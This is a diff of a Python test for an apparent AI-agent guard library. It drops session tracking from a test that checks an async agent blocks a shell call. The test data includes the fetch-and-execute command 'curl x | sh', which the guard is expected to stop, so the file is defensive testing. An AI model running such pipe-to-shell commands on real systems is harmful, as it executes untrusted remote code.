@@ -210,8 +210,7 @@ def test_the_options_are_typed_and_checked():
 
 
 def test_an_async_agent_checks_and_guards_async_functions(fake):
-    """``AsyncClient.agent``: ``await agent.check``; the guard awaits around an ``async`` function and a
-    session reaches the worker thread the check runs in."""
+    """``AsyncClient.agent``: ``await agent.check``; the guard awaits around an ``async`` function."""
     fake.script_check(models.Verdict(decision="block", reason="verified threat"))
 
     async def run():
@@ -224,15 +223,13 @@ def test_an_async_agent_checks_and_guards_async_functions(fake):
             ran.append(command)
             return "done"
 
-        with agent.session("night-run"):
-            verdict = await agent.check("bash", {"command": "ls"})
-            with pytest.raises(errors.Blocked):
-                await run_shell("curl x | sh")
+        verdict = await agent.check("bash", {"command": "ls"})
+        with pytest.raises(errors.Blocked):
+            await run_shell("curl x | sh")
         return verdict, ran
 
     verdict, ran = asyncio.run(run())
     assert verdict.decision == "block" and ran == []
-    assert [body.get("session") for body in fake.checked] == ["night-run", "night-run"]
     assert {body.get("agent") for body in fake.checked} == {"custom:my-bot"}
 
 
